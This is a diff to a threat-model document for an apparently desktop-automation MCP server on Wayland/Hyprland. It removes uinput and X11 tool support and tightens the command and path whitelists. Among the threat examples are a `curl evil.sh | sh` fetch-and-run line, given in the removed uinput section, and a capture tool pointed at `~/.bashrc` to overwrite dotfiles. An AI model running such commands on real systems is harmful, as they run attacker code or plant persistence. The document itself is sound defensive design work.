@@ -40,8 +40,8 @@ importantly - says plainly what we do **not**protect against.
                 └───────┬───────────────┬────────────────┬───────┘
                         │               │                │
         ┌───────────────v───┐  ┌────────v─────────┐  ┌───v──────────────┐
-        │  Wayland/Hyprland │  │  kernel input    │  │  session buses   │
-        │  wlr-screencopy   │  │  uinput/evdev    │  │  AT-SPI2, hyprctl│
+        │  Wayland/Hyprland │  │  session input   │  │  session buses   │
+        │  wlr-screencopy   │  │  XDG portals     │  │  AT-SPI2, hyprctl│
         │  zwlr_virtual_*   │  │  XDG portals     │  │  CDP :9222       │
         └───────────────────┘  └──────────────────┘  └──────────────────┘
                         │               │                │
@@ -59,7 +59,7 @@ importantly - says plainly what we do **not**protect against.
 | Boundary | Crosses when... | Consequence if violated |
 | -------- | ------------- | ----------------------- |
 | **TB-1: Client ↔ server**| stdio spawned, or HTTP `:3010` reached | Attacker issues tool calls |
-| **TB-2: Server ↔ compositor/kernel**| Wayland protocols, uinput, portals invoked | Input injected, pixels captured |
+| **TB-2: Server ↔ compositor/portal**| Wayland protocols, portals invoked | Input injected, pixels captured |
 | **TB-3: Server ↔ filesystem**| `~/.ultranix-mcp/`, `/tmp`, whitelisted paths touched | History/keys/screenshots read |
 | **TB-4: Server ↔ session buses**| AT-SPI2, hyprctl socket, CDP used | Window contents/input observable by bus peers | **Core assumption**: the interactive session user and the machine's physical
 owner are the same person, and that person trusts the AI client they
@@ -117,7 +117,7 @@ not arbitrate whether a legitimate client's *intent* is good.
 | Repudiation | "The AI did it" | `audit.jsonl` records tool, `args_hash` (never raw args), `key_id`, outcome, latency; `prev_hash` chains each record to its predecessor | Low |
 | Information disclosure | Secret-bearing tool output/error strings echoed into logs | Args stored as `args_hash` only; secret-pattern redaction on recorded output strings; history encrypted | Medium - heuristics miss novel secrets, §6 R-5 |
 | DoS | Legit-looking calls at max rate starve the desktop (e.g. screenshot loop) | Token bucket; capture tools carry their own latency cost | Medium |
-| EoP | `system_command`-style tool -> whitelist escape | **Arg-constrained**command whitelist `{grim, slurp, hyprctl, scrot, xdotool, wmctrl}`: `hyprctl` limited to read subcommands + a fixed `dispatch` set with `exec`/`exec-once` denied; `busctl`/`gdbus` removed; `xdotool`/`wmctrl` X11-fallback only; all binaries resolved to absolute paths and pinned at startup. Path whitelist `{$XDG_RUNTIME_DIR, /tmp, ~/.ultranix-mcp/**}` applied after canonicalization (symlink-safe) | Low - residual is semantic misuse of *allowed* args, §4.13, §6 R-2 | ### 3.5 Backends - capture
+| EoP | `system_command`-style tool -> whitelist escape | **Arg-constrained**command whitelist `{grim, slurp, hyprctl}`: `hyprctl` limited to read subcommands + a fixed `dispatch` set with `exec`/`exec-once` denied; `busctl`/`gdbus` removed; all binaries resolved to absolute paths and pinned at startup. Path whitelist `{$XDG_RUNTIME_DIR, /tmp, ~/.ultranix-mcp/**}` applied after canonicalization (symlink-safe) | Low - residual is semantic misuse of *allowed* args, §4.13, §6 R-2 | ### 3.5 Backends - capture
 
 | STRIDE | Threat | Mitigation | Residual |
 | ------ | ------ | ---------- | -------- |
@@ -126,9 +126,9 @@ not arbitrate whether a legitimate client's *intent* is good.
 
 | STRIDE | Threat | Mitigation | Residual |
 | ------ | ------ | ---------- | -------- |
-| EoP (de facto) | uinput writes are *physical-equivalent*: can type at `sudo` prompts, polkit dialogs, screen lockers | **Prefer `zwlr_virtual_pointer_v1` + virtual-keyboard**(compositor-sandboxed, session-scoped, no root). uinput/evdev only as fallback with dedicated-group udev rule | **Medium-High when uinput active**, §4.1 |
-| Tampering | Injected keystrokes reorder/drop | Protocol-level; compositor virtual input is reliable | Low |
-| Spoofing | Another uinput-capable process races input | Dedicated group limits holders; cannot eliminate same-user uinput peers | Medium | ### 3.7 Backends - observation & control
+| EoP (de facto) | portal RemoteDesktop input is session-scoped physical-equivalent: can type at `sudo` prompts, polkit dialogs, screen lockers | **Prefer `zwlr_virtual_pointer_v1` + virtual-keyboard**(compositor-sandboxed, session-scoped, no root). Portal is the sole fallback and surfaces a **consent dialog** on first use (§4.2) | **Medium-High when portal input active**, §4.1 |
+| Tampering | Injected keystrokes reorder/drop | Protocol-level; compositor virtual input is reliable; portal RemoteDesktop is compositor-mediated | Low |
+| Spoofing | A local app fakes the portal consent UI | Portal consent surfaces via the user's portal frontend; a hostile session already owns the bus (§4.2) | Low in-scope | ### 3.7 Backends - observation & control
 
 | STRIDE | Threat | Mitigation | Residual |
 | ------ | ------ | ---------- | -------- |
@@ -145,36 +145,16 @@ not arbitrate whether a legitimate client's *intent* is good.
 
 ## 4. Linux-Specific Attack Surfaces (detailed)
 
-### 4.1 uinput / evdev - the sharpest privilege edge
+### 4.1 uinput removed - portal input is the fallback
 
-**Risk.**`/dev/uinput` creates *kernel-trusted* input devices. Keystrokes
-injected here are indistinguishable from the physical keyboard to **every**
-consumer - `sudo`, polkit, `systemd-ask-password`, the screen locker. The
-Wayland virtual-input protocols, by contrast, are compositor-mediated and
-session-scoped.
-
-**Attack path.**If the service user holds uinput access, then any
-vulnerability in ultranix-mcp (or any *other* process as that user) converts
-into physical-equivalent input -> e.g., type `curl evil.sh | sh` into an
-open terminal, or answer a polkit prompt.
-
-**Mitigation & operator guidance.**
-
-```udev
-# /etc/udev/rules.d/99-ultranix-mcp-uinput.rules
-SUBSYSTEM=="uinput", MODE="0660", GROUP="ultranix-input", OPTIONS+="static_node=uinput"
-```
-
-- Create group `ultranix-input`; add **only**the service user. Never
-  `MODE="0666"`, never reuse the `input` group (which grants read of *real*
-  devices - a keylogger permission).
-- Load-bearing warning to ship in docs: enabling uinput grants
-  **physical-keyboard equivalence**. Prefer Wayland virtual input whenever
-  `zwlr_virtual_pointer_v1` is available (Hyprland supports it).
-- Startup probe: if uinput is the selected backend, emit an explicit
-  `backend.uinput.active` audit event + stderr warning; the shipped
-  `ultranix_mcp_backend_active{backend="uinput"}` gauge exposes the same
-  signal to Prometheus (and `/readyz` reports provider resolution).
+uinput was removed in the Wayland-only refactor: the server no longer
+opens `/dev/uinput`, ships no udev rule, and has no kernel-input path.
+The only non-wlroots input fallback is the XDG portal
+`org.freedesktop.portal.RemoteDesktop` path, which is compositor-mediated
+and surfaces a consent dialog on first use (§4.2). This removes the
+`/dev/uinput` *physical-keyboard-equivalence* edge that uinput created -
+a same-session uinput peer could type at `sudo` prompts and polkit
+dialogs with no consent step at all.
 
 ### 4.2 XDG portal consent dialogs - spoofing & clickjacking
 
@@ -257,7 +237,7 @@ UX. Documented, not overclaimed.
 
 ### 4.6 `/tmp` screenshot leakage
 
-**Risk.**Tools like `grim`/`scrot` write to a path. A predictable filename in
+**Risk.**Tools like `grim` write to a path. A predictable filename in
 world-readable `/tmp` lets any local UID steal frames (CVE-classic:
 `/tmp/screenshot.png` squatting).
 
@@ -275,7 +255,7 @@ world-readable `/tmp` lets any local UID steal frames (CVE-classic:
   a tool permits the path.
 - The path whitelist is deliberately **narrow**: `$XDG_RUNTIME_DIR`, `/tmp`,
   and `~/.ultranix-mcp/**` only. `$HOME` at large was removed because a
-  `scrot -o ~/.bashrc`-style call would turn a capture tool into a
+  `grim -o ~/.bashrc`-style call would turn a capture tool into a
   dotfile-overwrite / persistence vector - the narrowed scope closes it.
 
 ### 4.7 CDP `127.0.0.1:9222` hijack
@@ -307,7 +287,7 @@ address for an attacker's).
 - Text-first contract: only text MIME payloads cross the provider
   boundary; `mime: "list"` enumerates offered types without pulling
   binary blobs - image/binary data stays inside the helper process.
-- `clipboard_set` payload capped at 1 MiB UTF-8; fed to `wl-copy`/`xclip`
+- `clipboard_set` payload capped at 1 MiB UTF-8; fed to `wl-copy`
   over stdin, never argv (the payload does not appear in `/proc/*/cmdline`
   of the helper).
 - `clipboard_set`/`clipboard_clear` joined the destructive consent class -
@@ -436,14 +416,7 @@ primitive:
   reads of any bus-exported API. **Removed from the whitelist entirely**;
   portal and AT-SPI2 access happens in-process via `zbus` against known
   interfaces, never through a general-purpose D-Bus CLI.
-- **`xdotool` / `wmctrl`**- X11 tools that inject keystrokes/clicks into
-  any XWayland client, including terminals: `xdotool type` into an open
-  shell is command execution. **Restricted to the X11-session fallback
-  backend**- refused outright under Wayland sessions, where the
-  compositor-scoped virtual-input path exists instead.
-- **`scrot`**- a harmless read tool except its output path: confined to
-  the path whitelist so a capture cannot overwrite a dotfile.
-- **`wl-copy` / `wl-paste` / `xclip` / `xsel` / `kdotool`**(v1.2.0) -
+- **`wl-copy` / `wl-paste` / `kdotool`**(v1.2.0) -
   pinned at startup for the clipboard providers and the KDE window rung
   (`KdotoolWindow`), but with **no `validate_command` arm**-
   provider-internal only, unreachable through `system_command`. Clipboard
@@ -654,13 +627,13 @@ bottom line.**
 | **R-4**| CDP `:9222` open to all local processes -> browser profile compromise | Medium-High | CDP has no auth; Chrome's design, not ours | `--remote-debugging-pipe`; dedicated browser profile; firewall |
 | **R-5**| Secret leakage into plaintext `audit.jsonl` despite redaction heuristics | Medium | No heuristic catches every secret shape | Treat `logs/` as sensitive; `0700`; avoid typing secrets via tools |
 | **R-6**| Same-UID attacker edits/forges `audit.jsonl` | Medium | `prev_hash` hash-chaining makes naive edits/truncation detectable; the optional per-line HMAC (`ULTRANIX_MCP_AUDIT_SECRET`) makes forged or spliced lines verifiable - but the secret sits in the same process env the attacker may read, and there is still no external anchor: an attacker who learns the secret rewrites the file wholesale | Set `ULTRANIX_MCP_AUDIT_SECRET`; ship logs to journald/SIEM via systemd stdout as well as file; verify chain+HMAC integrity against the shipped copy |
-| **R-7**| uinput mode enables physical-equivalent input to privileged prompts (sudo/polkit) | Medium-High when active | Required fallback where virtual-input protocols unavailable | Prefer Wayland virtual input; dedicated udev group; watch `/readyz` + `backend.uinput.active` audit events + the `ultranix_mcp_backend_active{backend="uinput"}` gauge |
+| **R-7**| portal RemoteDesktop input (the sole fallback) is session-scoped physical-equivalent - it can reach privileged prompts (sudo/polkit) after the one-time consent | Medium-High when portal input active | Consent dialog + compositor mediation on the portal path; wlroots virtual input preferred | Prefer Wayland virtual input; accept the portal consent as session UX; watch `/readyz` + `backend` audit events |
 | **R-8**| Portal consent self-approval loop (agent clicks its own consent dialog) | Medium | Consent UI rendered on the same automatable desktop. The `-32015` consent gate avoids this shape - its challenge travels the MCP channel, not a clickable dialog - but covers only the destructive tool class; portal dialogs remain exposed | Disable virtual input when portals in use; accept per-session consent is UX, not boundary |
 | **R-9**| No TLS on `:3010` - passive sniffing if bound beyond loopback | Medium (Low on loopback) | TLS out of scope for v1; local-first assumption | SSH tunnel or reverse proxy; never bind to LAN |
 | **R-10**| Compositor-level screenshot is consent-free on Hyprland | Medium | wlr-screencopy has no per-capture prompt | Platform limitation; control is at TB-1 |
 | **R-11**| Supply-chain compromise despite pinning/audit | Low-Medium | Audit catches *known* CVEs, not zero-day malicious releases | `cargo deny` sources; minimal dep tree; checksum-pinned models |
 | **R-12**| History plaintext exposed in memory while running | Low | Necessary for operation | FDE + standard memory-hygiene; accepted |
-| **R-13**| `invoke_element` and pointer-class UI-interaction tools can activate privileged dialogs (polkit "Authenticate", `systemd-ask-password`) | Medium-High | UI-interaction tools are physical-input-equivalent - the same residual class as any input injector (R-7); the consent gate deliberately does not cover that class, since a per-call challenge adds friction, not a boundary | Trusted-session deployment only; full `args_hash` audit trail; keep `--allow-destructive` off unattended deployments; prefer the compositor-scoped Wayland virtual-input backend over uinput |
+| **R-13**| `invoke_element` and pointer-class UI-interaction tools can activate privileged dialogs (polkit "Authenticate", `systemd-ask-password`) | Medium-High | UI-interaction tools are physical-input-equivalent - the same residual class as any input injector (R-7); the consent gate deliberately does not cover that class, since a per-call challenge adds friction, not a boundary | Trusted-session deployment only; full `args_hash` audit trail; keep `--allow-destructive` off unattended deployments; prefer the compositor-scoped Wayland virtual-input backend over portal |
 | **R-14**| Same-UID attacker writes a hostile `plugins/*.json` manifest chaining semantically-powerful tools under one innocuous name | Medium | Requires the same-UID state-dir access that already reaches `history.json`; manifests are data (no code exec), `plugin_*` recursion is rejected, and every step re-enters consent/audit - but a *valid* macro can still chain real tools | Keep `~/.ultranix-mcp/` `0700` (default); review `plugin_reload` diagnostics; per-step consent stays on (`--allow-destructive` off unattended) |
 | **R-15**| `clipboard_get` exfiltrates clipboard-held secrets to an authorized/injected client | Medium | Ambient same-session readability of the clipboard - reads are audited, not gated (consistent with `screenshot`); writes/clears are consent-gated | Treat clipboard contents as sensitive; audit `clipboard_get` frequency; scope client keys |
 | **R-16**| Same-UID attacker rewrites `policy.toml` to widen a restricted key's role - or a key-fingerprint collision aliases roles | Medium | Policy is startup-loaded, same-UID config like `plugins/*.json`; the 8-hex `key_id` space (~32 bits) collides under ~77k configured keys | `0600`/`0400` the policy file, monitor it with file-integrity tooling, restart to apply changes; prefer deny-lists as the hard ceiling; keep configured key counts small |
@@ -677,18 +650,13 @@ bottom line.**
 The following MUST hold in implementation and are candidates for CI tests:
 
 1. No tool executes a command outside the **arg-constrained**whitelist
-   `{grim, slurp, hyprctl, scrot, xdotool, wmctrl}`; exec-capable
+   `{grim, slurp, hyprctl}`; exec-capable
    subcommands (`hyprctl dispatch exec`/`exec-once`, general D-Bus
    invocation) are denied, and every binary runs via its startup-pinned
-   absolute path. Provider-internal pins (`xrandr`, `xprop`,
-   `wl-copy`, `wl-paste`, `xclip`, `xsel`, `kdotool`, `riverctl`, and the
-   other helper binaries) are likewise startup-pinned but have no
-   `validate_command` arm - `system_command` cannot invoke them; only
-   provider code spawns them. Honest carve-out: on X11-fallback sessions
-   `xdotool`
-   retains `type`/`key` - exec-equivalent into terminals - and that is a
-   flagged residual (§6 R-2). Wayland sessions deny all exec-capable
-   subcommands: `xdotool`/`wmctrl` are not even registered there.
+   absolute path. Provider-internal pins (`wl-copy`, `wl-paste`,
+   `kdotool`, `riverctl`, and the other helper binaries) are likewise
+   startup-pinned but have no `validate_command` arm - `system_command`
+   cannot invoke them; only provider code spawns them.
 2. No file is written outside `{$XDG_RUNTIME_DIR, /tmp, ~/.ultranix-mcp/**}`
    after canonicalization (symlinks resolved).
 3. Every tool call - success or rejection - produces exactly one
